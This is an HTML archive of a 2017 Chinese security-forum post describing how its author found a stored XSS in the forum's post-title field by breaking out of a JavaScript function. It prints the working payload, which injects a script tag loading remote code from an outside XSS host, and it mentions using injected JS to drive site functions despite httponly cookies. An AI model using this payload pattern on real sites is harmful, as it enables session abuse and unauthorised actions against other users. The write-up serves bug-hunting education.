@@ -1,0 +1,164 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>土司某处储存XSS  非Markdown问题    (Markdown没找出来，打偏了)</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>土司某处储存XSS  非Markdown问题    (Markdown没找出来，打偏了)</h1>
+
+<div class="meta">
+
+作者：Shrimp
+
+<br>
+
+发布时间：2017-06-26 17:15:49
+
+<br>
+
+浏览：10726
+
+&nbsp;&nbsp;
+
+评论：25
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">土司某处储存XSS  非Markdown问题    (Markdown没找出来，打偏了)</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-06-26 17:15:49</span>
+<span class="meta_comments"><a href="articles-40693.html#comments">25</a></span>
+                        <span class="meta_author"><a href="members-profile-7520.html" title="Shrimp" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Shrimp</a></span>
+                        <span class="meta_eyes">10726</span>
+                        <span class="meta_thumbs_up">8</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<font size="5">【前奏】声明：本文基本没什么技术含量，就是细心，细心，细心。因为我太粗心了，所以我想用过程提醒大家细心。事情起因是这样婶的，老君哥最近为了方便广大白帽子代码上的交流，然后使用了“Markdown”编辑器，因为安全性问题在使用这个编辑器的第一时间老君哥就发了通告，告诉广大安全友人这个编辑器会存在各种问题，要注意安全的同时也让大家集中力量找出“马克荡”的安全问题。然后看到有一些人可能因为土司的名气然后借机利用Markdown的安全问题(网上早就有相关文章)在土司成功利用后来到处宣传自己，写文章没错，也没毛病，到处宣传我觉得就有点过分了，你是在说土司怎么怎么样？？还是说自己怎么怎么样？？？。呃。。。没办法说，每个人都不一样么毕竟，因为名气这个东西是很重要的。然后我心思拿出些些时间找找“马克荡”的编辑器的安全问题吧。测试了半天，发现老君哥似乎都修复了吧。。。找了半天毛都没找到，估测修复了吧，，，一点不给其他人玩玩的机会呀。不过在找的过程中发现了另一个有趣的储存XSS。下面就是正文。</font><br>
+<br>
+<br>
+<br>
+<font size="4"><br>
+【正文】首先，为了测试我随便编辑了一个我以前发布的帖子，在编辑的过程中，发现标题出会被某个地方所调用。如下图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/17062617177f8d6ca1e16d659b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/17062617177f8d6ca1e16d659b.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+看到文章页面有调用“标题”的地方。哎呦？？会不会存在问题呢？然后测试一下符号吧。什么左右尖括号，什么双引号，什么单引号。最终fuzzy的结果是左右尖括号不可用，双引号不可用，个人感觉应该是html转义了。但是单引号可用。那么咱们就试试构造一下弹窗来瞧瞧。<br>
+因为是dom型XSS所以需要闭合，然后嘞。如下图。发表一个文章为：');alert('xss');// 的文章看看。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/17062617178370f29132c7408f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/17062617178370f29132c7408f.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+虽然构造成功了，但是，好尴尬啊。。。为什么尴尬？？？自己看图！！！！<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/170626171816598f3f2337479d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/170626171816598f3f2337479d.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+当时就很纠结，这么2货的XSS，谁TM能点。是不是傻。。。不过对呀，function postToWb() 它不是一个函数么，完全可以再正文HTML中插入调用这个函数的标签不就完事了么，对吧。。。比如字体加大，字体加粗等等。对吧。利用一下标签。。。<br>
+结果跟2货似的测试了好多好多，发现都不可以用。。。完全被实体化了。╮(╯▽╰)╭&nbsp;&nbsp;感觉好尴尬啊。这么把问题提交给老君哥，我自己都觉得是不是有点太2逼了。。。感觉分分钟就会被忽略啊。。。后来想了一下，感觉还是自己太年轻啊(别臭不要脸了，自己都…………算了不说年龄了，上火，容我吃袋卫龙，喝瓶雪花)。既然可以闭合JS标签，为什么不去直接闭合postToWb这个函数？？？对吧。然后紧接着。闭合函数。不过标题有限制150个字符，不过嘛，刚刚好。<br>
+通过构造代码如下：<br>
+');}document.body.appendChild(document.createElement('script')).src='//gdd.gd/xss';{('<br>
+最终呢，如下图。不过要注意土司网站的cookie都是httponly的。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/17062617183aa28ec1f1146271.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/17062617183aa28ec1f1146271.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+因为土司网站是https的，所以必须加载https的，而我的网站是http的，SO。。。。<br>
+<br>
+不过不要以为httponly咱们就无可奈可了，虽然cookie方面基本不用去想了，但是咱们可以通过JS做一些其他有意义的事情，具体的相信你都知道了(通过JS操作一些功能传送门：<a href="https://www.t00ls.com/thread-40567-1-1.html" target="_blank">https://www.t00ls.com/thread-40567-1-1.html</a> )，好了，到这里应该结束了。<br>
+<br>
+TCV=4 这个问题应该出现不是一天两天了，只是没人细心注意对吧。</font></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/75/20_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-7520.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">Shrimp</span></a><span class="posts">65篇文章</span><span class="posts">713篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">互相学习技术而已。<br>
+请有空多访问一下本人的个人博客：<br>
+https://woj.app/</span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/qq411161555" target="_blank"></a><li><a href="http://weibo.com/qq411161555" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/qq411161555" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
